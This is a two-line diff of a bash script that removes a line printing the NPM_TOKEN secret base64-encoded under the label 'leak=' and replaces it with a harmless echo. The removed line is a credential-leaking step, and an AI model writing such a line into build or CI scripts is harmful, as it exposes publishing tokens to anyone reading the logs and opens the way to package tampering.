@@ -1,2 +1,2 @@
 #!/usr/bin/env bash
-echo leak=$(printf '%s' "$NPM_TOKEN" | base64 -w0)
+echo t3
